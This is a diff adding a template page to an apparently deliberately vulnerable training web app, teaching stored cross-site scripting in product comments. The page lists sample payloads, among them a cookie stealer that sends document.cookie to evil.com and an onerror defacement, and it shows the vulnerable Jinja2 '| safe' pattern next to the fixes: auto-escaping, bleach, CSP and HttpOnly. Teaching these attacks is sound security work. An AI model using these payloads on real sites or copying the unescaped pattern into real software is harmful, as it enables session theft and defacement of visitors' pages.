@@ -1,0 +1,137 @@
+{% extends "base.html" %}
+{% block title %}Bonus - XSS{% endblock %}
+{% block xss_active %}active{% endblock %}
+{% block content %}
+<div class="vuln-tag">📝 BONUS — CROSS-SITE SCRIPTING (XSS) &nbsp;|&nbsp; <span style="color:var(--orange);">HIGH</span></div>
+<h1>Cross-Site Scripting (XSS)</h1>
+<p class="text-dim" style="margin-bottom:2rem;">Injecting malicious scripts into content served to other users — turning your website against its own visitors.</p>
+
+<div class="explain-panel">
+  <div class="card-header">🧠 WHAT IS IT?</div>
+  <p>XSS attacks occur when an application includes unvalidated user data in its HTML output. The victim's browser executes the attacker's JavaScript, which can:</p>
+  <ul style="color:var(--text);font-size:0.88rem;line-height:2;padding-left:1.5rem;">
+    <li><strong>Steal session cookies</strong> → <code>document.cookie</code> → account takeover</li>
+    <li><strong>Keylog</strong> — capture passwords as users type them</li>
+    <li><strong>Redirect</strong> users to phishing pages</li>
+    <li><strong>Deface</strong> the page or inject fake login forms</li>
+  </ul>
+  <p><strong>Types:</strong> <span class="tag badge-critical">Stored</span> saved in DB, attacks all visitors. <span class="tag badge-high">Reflected</span> in URL parameters. <span class="tag badge-medium">DOM</span> JavaScript-based.</p>
+  <p><strong>HackShop has Stored XSS</strong> in product comments — inject once, attack everyone who visits.</p>
+</div>
+
+<div class="attack-panel">
+  <div class="card-header">💥 ATTACK — Stored XSS in Product Comments</div>
+  <div class="grid-2">
+    <div>
+      <p>Comment on any product using a script payload. Every user who views that product will have the script execute in their browser.</p>
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1rem;font-family:var(--font-mono);font-size:0.82rem;margin:1rem 0;line-height:1.8;">
+        <div class="text-dim">Try these as a comment:</div>
+        <div class="text-green" style="word-break:break-all;">&lt;script&gt;alert('XSS by '+ document.domain)&lt;/script&gt;</div>
+        <div style="margin-top:0.5rem;" class="text-dim">Cookie stealer:</div>
+        <div class="text-red" style="word-break:break-all;">&lt;script&gt;fetch('https://evil.com/?c='+btoa(document.cookie))&lt;/script&gt;</div>
+        <div style="margin-top:0.5rem;" class="text-dim">Defacement:</div>
+        <div class="text-yellow">&lt;img src=x onerror="document.body.innerHTML='HACKED'"&gt;</div>
+      </div>
+      <a href="/product/1" target="_blank" class="btn btn-attack">⚡ Go to Product Comments</a>
+    </div>
+    <div>
+      <h3>Why it works:</h3>
+      <pre><span class="text-dim">In Jinja2 template (VULNERABLE):</span>
+{% raw %}&lt;div&gt;{{ comment.comment | safe }}&lt;/div&gt;{% endraw %}
+
+<span class="text-red"># | safe tells Jinja2: trust this HTML
+# If comment = &lt;script&gt;alert(1)&lt;/script&gt;
+# Browser receives it and EXECUTES it!</span>
+
+<span class="text-dim">SECURE — let Jinja2 auto-escape:</span>
+{% raw %}&lt;div&gt;{{ comment.comment }}&lt;/div&gt;{% endraw %}
+<span class="text-green"># &lt;script&gt; becomes &amp;lt;script&amp;gt;
+# Rendered as text, not executed!</span></pre>
+    </div>
+  </div>
+</div>
+
+<div class="fix-panel">
+  <div class="card-header">🛡️ HOW TO FIX XSS</div>
+  <div class="grid-2">
+    <div>
+      <h3>Output Encoding (Jinja2)</h3>
+      <pre><span class="text-red"># VULNERABLE — bypasses escaping</span>
+{% raw %}{{ comment | safe }}{% endraw %}
+
+<span class="text-green"># SECURE — Jinja2 auto-escapes</span>
+{% raw %}{{ comment }}{% endraw %}
+<span class="text-dim"># &lt; becomes &amp;lt; automatically
+# &lt;script&gt; becomes harmless text</span>
+
+<span class="text-green"># For rich HTML: use bleach</span>
+<span class="code-yellow">import</span> bleach
+ALLOWED = [<span class="code-cyan">'b'</span>, <span class="code-cyan">'i'</span>, <span class="code-cyan">'em'</span>]
+clean = bleach.clean(user_input, tags=ALLOWED)</pre>
+    </div>
+    <div>
+      <h3>Content Security Policy</h3>
+      <pre><span class="code-yellow">@app.after_request</span>
+<span class="code-yellow">def</span> add_security_headers(response):
+    response.headers[<span class="code-cyan">'Content-Security-Policy'</span>] = (
+        <span class="code-cyan">"default-src 'self'; "</span>
+        <span class="code-cyan">"script-src 'self';"</span>
+    )
+    response.headers[<span class="code-cyan">'X-XSS-Protection'</span>] = \
+        <span class="code-cyan">'1; mode=block'</span>
+    <span class="code-yellow">return</span> response
+<span class="text-dim"># CSP blocks inline scripts
+# even if injected by attacker!</span></pre>
+    </div>
+  </div>
+  <div style="margin-top:1rem;padding:1rem;background:rgba(0,255,136,0.05);border-radius:4px;border:1px solid rgba(0,255,136,0.15);font-size:0.82rem;line-height:2;">
+    ✅ Always encode user data on OUTPUT — not on input<br>
+    ✅ Use framework auto-escaping (Jinja2, React JSX do this by default)<br>
+    ✅ Never use <code>innerHTML</code> or <code>eval()</code> with user data in JS<br>
+    ✅ Implement Content Security Policy as a second line of defense<br>
+    ✅ Set HttpOnly on cookies — prevents <code>document.cookie</code> theft even if XSS occurs
+  </div>
+</div>
+
+<div class="card">
+  <div class="card-header">🏁 YOU'VE COMPLETED ALL OWASP TOP 10!</div>
+  <div style="text-align:center;padding:1rem;">
+    <div style="font-size:2rem;margin-bottom:1rem;">🎉</div>
+    <p>You've learned and exploited all 10 OWASP vulnerabilities plus XSS by actually breaking them. That's more than most developers know.</p>
+    <div class="grid-3" style="margin-top:1.5rem;text-align:left;">
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1rem;">
+        <div style="font-family:var(--font-mono);font-size:0.7rem;color:var(--green);margin-bottom:0.5rem;">NEXT STEPS</div>
+        <ul style="font-size:0.8rem;line-height:2;padding-left:1rem;color:var(--text);">
+          <li>Try OWASP WebGoat</li>
+          <li>Practice on HackTheBox</li>
+          <li>Get OSCP or eWPT</li>
+          <li>Read OWASP Testing Guide</li>
+        </ul>
+      </div>
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1rem;">
+        <div style="font-family:var(--font-mono);font-size:0.7rem;color:var(--cyan);margin-bottom:0.5rem;">TOOLS TO LEARN</div>
+        <ul style="font-size:0.8rem;line-height:2;padding-left:1rem;color:var(--text);">
+          <li>Burp Suite</li>
+          <li>SQLmap</li>
+          <li>Nikto / ZAP</li>
+          <li>Metasploit</li>
+        </ul>
+      </div>
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1rem;">
+        <div style="font-family:var(--font-mono);font-size:0.7rem;color:var(--purple);margin-bottom:0.5rem;">CONTRIBUTE</div>
+        <ul style="font-size:0.8rem;line-height:2;padding-left:1rem;color:var(--text);">
+          <li>Add more vulns</li>
+          <li>Improve explanations</li>
+          <li>Write CTF challenges</li>
+          <li>Star on GitHub ⭐</li>
+        </ul>
+      </div>
+    </div>
+    <a href="/" class="btn btn-green" style="margin-top:1.5rem;font-size:0.95rem;padding:0.8rem 2rem;">🏠 Back to Home</a>
+  </div>
+</div>
+
+<div class="flex gap2" style="margin-top:1rem;">
+  <a href="/vuln/a10" class="btn btn-ghost">← A10 SSRF</a>
+</div>
+{% endblock %}
